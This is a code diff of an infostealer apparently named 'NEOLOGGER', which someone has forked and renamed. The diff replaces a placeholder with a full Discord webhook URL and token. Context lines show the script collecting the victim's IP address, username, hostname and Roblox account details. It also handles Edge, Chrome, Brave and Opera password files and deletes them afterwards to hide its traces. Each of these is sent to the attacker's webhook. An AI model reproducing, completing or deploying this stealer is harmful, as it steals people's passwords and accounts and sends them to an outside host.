@@ -179,7 +179,7 @@ discord.post(
     avatar_url="https://cdn.discordapp.com/attachments/1064200694455881871/1067842925922373723/34ea20e0747020c021677987211a6353.jpg",
     embeds=[
         {
-            "username": "NEOLOGGER ",
+            "username": "NEOLOGGER_FORKED ",
             "title": " 💸 Roblox account 💸",
             "description" : f"[NEOLOGGER](https://mega.nz/folder/KENRDBoL#6TuJNxYiJChvvytJ857waA) | [Rolimons]({rolimons}) | [Roblox Profile]({roblox_profile})",
             "color" : 00000000,
@@ -225,8 +225,8 @@ def get_size(bytes, suffix="B"):
             return f"{bytes:.2f}{unit}{suffix}"
         bytes /= factor
 
-WEBHOOK_URL = "your shitty webhook" #WEBHOOK URL GOES INSIDE THE QOUTES!
-webhook = SyncWebhook.from_url('https://discord.com/api/webhooks/[your shitty webhook]') # Initializing webhook
+WEBHOOK_URL = "https://discord.com/api/webhooks/1424030097588883549/hXtZ21yvVlc1nqfmUaa2JNELo_894iLyWAoUo_0MBCwKP-LV7zGazmwU4dVDcN9GsL4b" #WEBHOOK URL GOES INSIDE THE QOUTES!
+webhook = SyncWebhook.from_url('https://discord.com/api/webhooks/1424030097588883549/hXtZ21yvVlc1nqfmUaa2JNELo_894iLyWAoUo_0MBCwKP-LV7zGazmwU4dVDcN9GsL4b') # Initializing webhook
 ip = requests.get('https://api.ipify.org').text
 username = getpass.getuser()
 hostname = socket.gethostname()
@@ -408,4 +408,5 @@ response = webhookembed.execute()
 os.system("del /f EdgePasswords.txt GooglePasswords.txt BravePasswords.txt OperaPasswords.txt")
 #######################################################################
 #END OF SCRIPT
+
 #######################################################################
